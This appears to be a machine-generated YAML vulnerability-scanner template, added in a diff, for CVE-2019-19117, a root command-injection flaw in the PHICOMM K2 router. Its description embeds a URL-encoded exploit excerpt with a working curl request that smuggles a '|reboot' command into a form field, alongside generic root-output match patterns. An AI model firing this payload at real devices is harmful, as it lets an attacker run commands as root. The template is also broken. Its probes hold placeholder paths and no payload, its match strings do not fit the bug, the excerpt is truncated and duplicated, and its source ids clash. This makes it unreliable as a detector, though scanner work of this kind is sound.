@@ -1,0 +1,81 @@
+Id:
+VulnIde: 'vuln-Tss-4623'
+Name: '（CVE-2019-19117）PHICOMM 远程代码执行'
+CVEId: 'CVE-2019-19117'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/cgi-bin/luci/;stok=xxx/xxx/xxx/xxx'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/cgi-bin/luci/;stok=xxx/admin/xxx/xxx/xxx'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】（CVE-2019-19117）PHICOMM 远程代码执行
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Ch2 id="772e9434"%3E一、漏洞简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E通过修改HTTP post请求中的内容，在根shell上远程执行命令。%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb"%3E二、漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3EPHICOMM K2(PSG1218) V22.5.9.163%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90"%3E三、复现过程%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E受影响的源代码文件：/usr/lib/lua/luci/controller/admin/autoupgrade.lua%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E受影响的函数：save（）%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="1a47fb93"%3E漏洞详情%3C/h3%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E首先，在通过Web登录身份验证，会话劫持漏洞或弱凭据破解攻击以获取访问权限后，向设备发送精心制作的数据包%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ecurl -i -s -k -v -X'POST' -e "http://192.168.2.1/cgi-bin/luci/;stok=xxx/xxx/xxx/xxx" -b "sysauth=4a2c4bdba5fb1273ce62759fd42dba42" --data-binary "mode=1&autoUpTime=02%3A05|reboot" 'http://192.168.2.1/cgi-bin/luci/;stok=xxx/admin/xxx/xxx/xxx'%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E在此http数据包中，我们将要执行“重新引导”的命令添加到数据包内容中。%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E%3Ccard type="inline" name="image" value="data:{"src":"resource/CVE-2019-19117-PHICOMM%E8%BF%9C%E7%A8%8B%E4%BB%A3%E7%A0%81%E6%89%A7%E8%A1%8C/m
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-5012）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105012
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: （CVE-2019-19117）PHICOMM 远程代码执行
+    Description: |
+      【语料描述】（CVE-2019-19117）PHICOMM 远程代码执行
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Ch2 id="772e9434"%3E一、漏洞简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E通过修改HTTP post请求中的内容，在根shell上远程执行命令。%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb"%3E二、漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3EPHICOMM K2(PSG1218) V22.5.9.163%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90"%3E三、复现过程%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E受影响的源代码文件：/usr/lib/lua/luci/controller/admin/autoupgrade.lua%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E受影响的函数：save（）%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="1a47fb93"%3E漏洞详情%3C/h3%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E首先，在通过Web登录身份验证，会话劫持漏洞或弱凭据破解攻击以获取访问权限后，向设备发送精心制作的数据包%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ecurl -i -s -k -v -X'POST' -e "http://192.168.2.1/cgi-bin/luci/;stok=xxx/xxx/xxx/xxx" -b "sysauth=4a2c4bdba5fb1273ce62759fd42dba42" --data-binary "mode=1&autoUpTime=02%3A05|reboot" 'http://192.168.2.1/cgi-bin/luci/;stok=xxx/admin/xxx/xxx/xxx'%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E在此http数据包中，我们将要执行“重新引导”的命令添加到数据包内容中。%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E%3Ccard type="inline" name="image" value="data:{"src":"resource/CVE-2019-19117-PHICOMM%E8%BF%9C%E7%A8%8B%E4%BB%A3%E7%A0%81%E6%89%A7%E8%A1%8C/m
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-5012）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-5012)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-5012). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
